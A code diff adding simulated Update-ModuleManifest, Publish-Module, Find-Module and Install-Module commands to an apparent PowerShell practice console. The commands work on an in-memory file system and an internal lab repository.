+    if (!nd) throw new PSError("Update-ModuleManifest : Cannot find path '" + this.resolvePath(p) + "' because it does not exist.");
+    var c = nd.content;
+    if (b.has('ModuleVersion')) c = c.replace(/(ModuleVersion\s*=\s*')[^']*(')/, '$1' + toStr(b.get('ModuleVersion')) + '$2');
+    if (b.has('Description')) c = c.replace(/(Description\s*=\s*')[^']*(')/, '$1' + toStr(b.get('Description')).replace(/'/g, "''") + '$2');
+    if (b.has('ReleaseNotes')) c = /ReleaseNotes\s*=/.test(c) ? c.replace(/(ReleaseNotes\s*=\s*')[^']*(')/, '$1' + toStr(b.get('ReleaseNotes')).replace(/'/g, "''") + '$2') : c.replace(/\r?\n\}\s*$/, "\r\n# Release notes for this version\r\nReleaseNotes = '" + toStr(b.get('ReleaseNotes')).replace(/'/g, "''") + "'\r\n\r\n}\r\n");
+    if (b.sw('WhatIf')) { this.emitText('What if: Performing the operation "Update" on target "' + nd.path + '".'); return []; }
+    this.writeFile(nd.path, c, false);
+    return [];
+  });
+  def('Publish-Module', 'Publishes a module to a repository so others can install it.', function (b) {
+    var self = this, repo = x4Repo(this, b.has('Repository') ? b.get('Repository') : 'PSGallery');
+    if (/powershellgallery/i.test(repo.SourceLocation)) throw new PSError("Publish-Module : This lab only publishes to the internal file share. Work modules must never go to the public PowerShell Gallery. Use -Repository with your file-share repository.");
+    var dir;
+    if (b.has('Path')) dir = this.node(toStr(b.get('Path')));
+    else { var nm = toStr(b.get('Name', 0)); this.modulePaths().some(function (mp) { var d = self.node(mp + '\\' + nm); if (d) { dir = d; return true; } return false; }); }
+    if (!dir || dir.type !== 'dir') throw new PSError("Publish-Module : The specified module '" + toStr(b.get('Name', 0) || b.get('Path')) + "' was not published because no module with that name was found in any module directory.");
+    var name = this.leafOf(dir.path), man = this.node(dir.path + '\\' + name + '.psd1');
+    if (!man) throw new PSError("Publish-Module : The module '" + name + "' has no manifest (" + name + ".psd1). Create one with New-ModuleManifest before publishing.");
+    var ver = toStr(psd1Value(man.content, 'ModuleVersion') || ''), desc = toStr(psd1Value(man.content, 'Description') || ''), author = toStr(psd1Value(man.content, 'Author') || '');
+    if (!desc) throw new PSError("Publish-Module : The module manifest '" + man.path + "' is missing a Description. Add one before publishing.");
+    if (x4Packages(this, repo).some(function (pk) { return pk.Name.toLowerCase() === name.toLowerCase() && x4VerCmp(pk.Version, ver) === 0; }))
+      throw new PSError("Publish-Module : The module '" + name + "' with version '" + ver + "' cannot be published as the current version '" + ver + "' is already available in the repository '" + repo.SourceLocation + "'. Raise ModuleVersion in the manifest first.");
+    var files = {};
+    Object.keys(this.fs).forEach(function (k) { var n = self.fs[k]; if (n.type === 'file' && k.indexOf(dir.path.toLowerCase() + '\\') === 0) files[n.path.substr(dir.path.length + 1)] = n.content; });
+    var target = repo.SourceLocation + '\\' + name + '.' + ver + '.nupkg';
+    if (b.sw('WhatIf')) { this.emitText('What if: Performing the operation "Publish-Module" on target "Version \'' + ver + '\' of module \'' + name + '\'".'); return []; }
+    this.writeFile(target, JSON.stringify({ Name: name, Version: ver, Description: desc, Author: author, Files: files }), false);
+    if (b.sw('Verbose')) this.emitText("VERBOSE: Successfully published module '" + name + "' to the module publish location '" + repo.SourceLocation + "'.", 'warn');
+    return [];
+  });
+  def('Find-Module', 'Finds modules in a repository.', function (b) {
+    var self = this, repos = b.has('Repository') ? toArr(b.get('Repository')).map(function (r) { return x4Repo(self, r); }) : this.psRepos().filter(function (r) { return !/powershellgallery/i.test(r.SourceLocation); });
+    var n = b.get('Name', 0), re = n === undefined ? null : wildToRe(n), out = [];
+    repos.forEach(function (repo) {
+      var pk = x4Packages(self, repo).filter(function (p) { return !re || re.test(p.Name); });
+      if (!b.sw('AllVersions')) { var best = {}; pk.forEach(function (p) { var k = p.Name.toLowerCase(); if (!best[k] || x4VerCmp(p.Version, best[k].Version) > 0) best[k] = p; }); pk = Object.keys(best).map(function (k) { return best[k]; }); }
+      pk.sort(function (a, c) { return a.Name.localeCompare(c.Name) || x4VerCmp(c.Version, a.Version); }).forEach(function (p) { out.push({ __type: 'PSRepositoryItemInfo', Version: p.Version, Name: p.Name, Repository: repo.Name, Description: p.Description, Author: p.Author }); });
+    });
+    if (!out.length && n !== undefined) throw new PSError("Find-Module : No match was found for the specified search criteria and module name '" + toStr(n) + "'. Try Get-PSRepository to see all available registered module repositories.");
+    return out;
+  });
+  def('Install-Module', 'Installs a module from a repository.', function (b) {
+    var self = this, n = toStr(b.get('Name', 0)), repos = b.has('Repository') ? [x4Repo(this, b.get('Repository'))] : this.psRepos().filter(function (r) { return !/powershellgallery/i.test(r.SourceLocation); });
+    var pick = null, repo = null;
+    repos.forEach(function (r) { x4Packages(self, r).forEach(function (p) {
+      if (p.Name.toLowerCase() !== n.toLowerCase()) return;
+      if (b.has('RequiredVersion') && x4VerCmp(p.Version, b.get('RequiredVersion')) !== 0) return;
+      if (!pick || x4VerCmp(p.Version, pick.Version) > 0) { pick = p; repo = r; }
+    }); });
+    if (!pick) throw new PSError("Install-Module : No match was found for the specified search criteria and module name '" + n + "'. Try Get-PSRepository to see all available registered module repositories.");
+    var scope = b.has('Scope') ? toStr(b.get('Scope')) : 'AllUsers';
+    var root = (/currentuser/i.test(scope) ? this.home + '\\Documents\\WindowsPowerShell\\Modules' : 'C:\\Program Files\\WindowsPowerShell\\Modules') + '\\' + pick.Name + '\\' + pick.Version;
+    if (this.node(root) && !b.sw('Force')) { this.emitText("WARNING: Version '" + pick.Version + "' of module '" + pick.Name + "' is already installed at '" + root + "'. To reinstall, add -Force.", 'warn'); return []; }
+    if (b.sw('WhatIf')) { this.emitText('What if: Performing the operation "Install-Module" on target "Version \'' + pick.Version + '\' of module \'' + pick.Name + '\'".'); return []; }
+    if (repo.InstallationPolicy !== 'Trusted' && !b.sw('Force')) {
+      this.emitText("Untrusted repository\nYou are installing the modules from an untrusted repository. If you trust this repository, change its InstallationPolicy value by running the Set-PSRepository cmdlet. Are you sure you want to install the modules from '" + repo.Name + "'?\n[Y] Yes  [A] Yes to All  [N] No  [L] No to All  [S] Suspend  [?] Help (default is \"N\"):", 'out');
+      this.emitText('(Practice console: a real window waits for your answer here. Pretending you typed Y.)', 'note');
+    }
+    var mk = function (p) { var parts = p.split('\\'), acc = ''; parts.forEach(function (x, i) { acc = i ? acc + '\\' + x : x; if (i && !self.node(acc)) self.fs[acc.toLowerCase()] = { type: 'dir', path: acc, mtime: new Date(), ctime: new Date() }; }); };
+    mk(root);
+    Object.keys(pick.Files).forEach(function (rel) { var full = root + '\\' + rel; mk(full.substr(0, full.lastIndexOf('\\'))); self.writeFile(full, pick.Files[rel], false); });
+    return [];
+  });
 
   var PSSim = {
     createSession: function (opts) { return new Session(opts); },
